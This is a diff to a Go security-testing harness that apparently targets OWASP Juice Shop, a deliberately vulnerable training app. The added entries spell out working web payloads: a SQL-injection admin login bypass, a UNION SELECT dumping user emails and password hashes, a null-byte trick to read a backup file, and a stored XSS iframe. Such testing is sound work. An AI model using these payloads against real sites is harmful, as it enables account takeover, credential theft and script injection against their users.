@@ -17,6 +17,29 @@ var juiceShop = app{
 	Ready:  "/rest/admin/application-version",
 	Visit:  shop,
 	Found:  []string{"/ftp", "/metrics", "/api-docs/"},
+	Attacks: []attack{
+		{
+			Name: "log in as the administrator with SQL injection", Method: http.MethodPost, Path: "/rest/user/login",
+			ContentType: "application/json", Body: `{"email":"' or 1=1--","password":"a"}`,
+			Status: http.StatusOK, Reveals: `"token"`,
+		},
+		{
+			Name: "read all accounts with SQL injection", Method: http.MethodGet,
+			Path: "/rest/products/search?q=" +
+				escape("zz')) UNION SELECT id,email,password,4,5,6,7,8,9,10 FROM Users--"),
+			Status: http.StatusOK, Reveals: "admin@juice-sh.op",
+		},
+		{
+			Name: "read a backup file with a null byte", Method: http.MethodGet, Path: "/ftp/package.json.bak%2500.md",
+			Status: http.StatusOK, Reveals: `"dependencies"`,
+		},
+		{
+			Name: "store a script as an e-mail address", Method: http.MethodPost, Path: "/api/Users/",
+			ContentType: "application/json",
+			Body:        `{"email":"<iframe src=\"javascript:alert(` + "`xss`" + `)\">","password":"Hemligt-1"}`,
+			Status:      http.StatusCreated, Reveals: "",
+		},
+	},
 }
 
 // shop signs up, looks around, buys something and writes a few texts.
